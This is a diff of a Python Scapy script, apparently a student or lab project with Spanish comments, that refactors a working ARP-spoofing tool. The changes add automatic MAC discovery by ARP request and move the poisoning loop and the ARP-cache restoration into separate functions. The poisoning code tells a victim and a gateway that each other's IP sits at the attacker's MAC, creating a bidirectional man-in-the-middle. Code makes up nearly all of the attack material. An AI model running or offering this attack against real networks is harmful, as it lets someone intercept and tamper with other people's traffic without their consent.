@@ -1,12 +1,31 @@
-from scapy.all import  Ether, ARP, Padding, conf
+from scapy.all import  Ether, ARP, Padding, conf, get_if_hwaddr, srp
 import time
 import re
 import argparse
 
 
-MI_MAC ="52:54:00:b1:ee:2c"
-VICTIMA_MAC ="52:54:00:9d:9b:46"
-GATEWAY_MAC ="52:54:00:ae:c4:9f"
+def enviar_paquete(paquete,interface):
+    return srp(
+        paquete, timeout=2, verbose=0, iface=interface
+    ) 
+
+def get_paquete(ip_buscar):
+    arp = ARP(
+        op=1,
+        pdst=ip_buscar
+    )  
+    ether = Ether(
+        dst="ff:ff:ff:ff:ff:ff"
+    )  # Es la MAC de broadcast, con esto todos los dipositivos reciben el broadcast
+
+    paquete = ether / arp
+    return paquete
+
+def get_mac_by_ip(ip_buscar, interface):
+    paquete=get_paquete(ip_buscar)
+    si_rta, no_rta = enviar_paquete(paquete, interface)
+    return si_rta[0][1]["Ether"].src
+
 
 def validate_mac(mac):
     if mac.strip() == "":
@@ -98,7 +117,7 @@ def validate_ip_base(ip):
             if mascara < 16:  # la mascara no puede ser menor a 16
                 print(f"[!] '{ip}': máscara incoherente para esa clase privada"); return -1
         case _:  # cualquier otro caso es invalido porque no es privada
-             print(f"[!] '{ip}': no es una IP privada (RFC1918)"); return -1
+            print(f"[!] '{ip}': no es una IP privada (RFC1918)"); return -1
 # --- AQUÍ COMIENZA LA OPERACIÓN AND ---
     
     # 1. Convertimos los 4 octetos en un solo número entero de 32 bits
@@ -160,23 +179,49 @@ def create_packet(mi_mac, ip_victima, mac_victima, ip_robada):
 def get_timer(args):
     return 1 / args.rate
 
+def attack(s, packet_1, packet_2, cont, timer, duration):
+    if duration != 0:
+        fin = time.time() + duration
+    try:
+        while True:
+            if duration != 0 and time.time() >= fin:
+                break
+            s.send(packet_1)                # mandás por el socket ya abierto
+            s.send(packet_2)
+            # -> MITM bidireccional; el reenvío lo hace el kernel con ip_forward=1
+            cont += 1
+            time.sleep(timer)
+    except KeyboardInterrupt:
+        pass
+    return cont
+
+
+def restore(s, packet_1_restaurador, packet_2_restaurador):
+    # RESTAURACIÓN: mandamos los mapas VERDADEROS varias veces porque ARP
+    # es best-effort (sin ACK) y queremos que la última palabra sea la real.
+    for i in range(5):
+        s.send(packet_1_restaurador)
+        time.sleep(0.2)
+        s.send(packet_2_restaurador)
+        time.sleep(0.2)
 
 def start():
+        
     args = validat_args()
     red_victima = args.ivictima
-    mac_victima = args.mvictima if args.mvictima else VICTIMA_MAC
     red_gateway = args.igateway
-    mac_gateway = args.mgateway if args.mgateway else GATEWAY_MAC
 
     resultado1 = validate_ipv4(red_victima)
     resultado2 = validate_ipv4(red_gateway)
-
 
     if resultado2 == -1 or resultado1 == -1:
         return
 
     ip_victima = resultado1
     ip_gateway = resultado2
+    mac_victima = args.mvictima if args.mvictima else get_mac_by_ip(ip_victima, args.iface)
+    mac_gateway = args.mgateway if args.mgateway else get_mac_by_ip(ip_gateway, args.iface)
+
 
     resultado3 = validate_mac(mac_victima)
     resultado4 = validate_mac(mac_gateway)
@@ -194,8 +239,9 @@ def start():
         print("[!] víctima y gateway no están en la misma subred, abortando"); return
     
 
-    if args.duration != 0:
-        fin = time.time() + args.duration
+    mac_propia = get_if_hwaddr(args.iface)
+
+    
     cont = 0
     timer = get_timer(args)
 
@@ -203,63 +249,29 @@ def start():
 
     if args.mode == 2:
 
-        packet_1 = create_packet(MI_MAC, ip_victima,mac_victima, ip_gateway) # packet_1 envenena a la víctima (le dice que el gateway está en nuestra MAC)
-        packet_2 = create_packet(MI_MAC, ip_gateway, mac_gateway, ip_victima) # packet_2 envenena al gateway (le dice que la víctima está en nuestra MAC)
-        # -> MITM bidireccional; el reenvío lo hace el kernel con ip_forward=1
-    
-        try:
-            while True:
-                if args.duration != 0 and time.time() >= fin:
-                    break
-                s.send(packet_1)                # mandás por el socket ya abierto
-                s.send(packet_2)
-                cont += 1
-                time.sleep(timer)
-        except KeyboardInterrupt:
-            pass
-        finally:
-            # RESTAURACIÓN: mandamos los mapas VERDADEROS varias veces porque ARP
-            # es best-effort (sin ACK) y queremos que la última palabra sea la real.
-            packet_1_restaurador = create_packet(mac_gateway, ip_victima,mac_victima, ip_gateway)
-            packet_2_restaurador = create_packet(mac_victima, ip_gateway,mac_gateway, ip_victima)
-            for i in range(5):
-                s.send(packet_1_restaurador)
-                time.sleep(0.2)
-                s.send(packet_2_restaurador)
-                time.sleep(0.2)
-            s.close()  
+        packet_1 = create_packet(mac_propia, ip_victima,mac_victima, ip_gateway) # packet_1 envenena a la víctima (le dice que el gateway está en nuestra MAC)
+        packet_2 = create_packet(mac_propia, ip_gateway, mac_gateway, ip_victima) # packet_2 envenena al gateway (le dice que la víctima está en nuestra MAC)
+        
+        packet_1_restaurador = create_packet(mac_gateway, ip_victima,mac_victima, ip_gateway)
+        packet_2_restaurador = create_packet(mac_victima, ip_gateway,mac_gateway, ip_victima)
 
     elif args.mode == 1:
-        packet_1 = create_packet_whohas(MI_MAC, ip_gateway, ip_victima)
-        packet_2 = create_packet_whohas(MI_MAC, ip_victima, ip_gateway)
+        packet_1 = create_packet_whohas(mac_propia, ip_gateway, ip_victima)
+        packet_2 = create_packet_whohas(mac_propia, ip_victima, ip_gateway)
 
-        try:
-            while True:
-                if args.duration != 0 and time.time() >= fin:
-                    break
-                s.send(packet_1)                # mandás por el socket ya abierto
-                s.send(packet_2)
-                cont += 1
-                time.sleep(timer)
-        except KeyboardInterrupt:
-            pass
-        finally:
-            # RESTAURACIÓN: mandamos los mapas VERDADEROS varias veces porque ARP
-            # es best-effort (sin ACK) y queremos que la última palabra sea la real.
-            packet_1_restaurador = create_packet_whohas(mac_gateway, ip_gateway, ip_victima)
-            packet_2_restaurador = create_packet_whohas(mac_victima, ip_victima, ip_gateway)
-            for i in range(5):
-                s.send(packet_1_restaurador)
-                time.sleep(0.2)
-                s.send(packet_2_restaurador)
-                time.sleep(0.2)
-            s.close()  
-    
+        packet_1_restaurador = create_packet_whohas(mac_gateway, ip_gateway, ip_victima)
+        packet_2_restaurador = create_packet_whohas(mac_victima, ip_victima, ip_gateway)
+
     else:
         print("modo incorrecto")
         s.close()
+        return
     
-    print(f"Paquetes mandados: {cont}")
+    cont = attack(s, packet_1, packet_2, cont, timer, args.duration)
+    restore(s, packet_1_restaurador, packet_2_restaurador)
+    s.close()
+    
+    print(f"Paquetes mandados: {cont}") # no cuento los de restauracion
 
 if __name__ == "__main__":
       start()
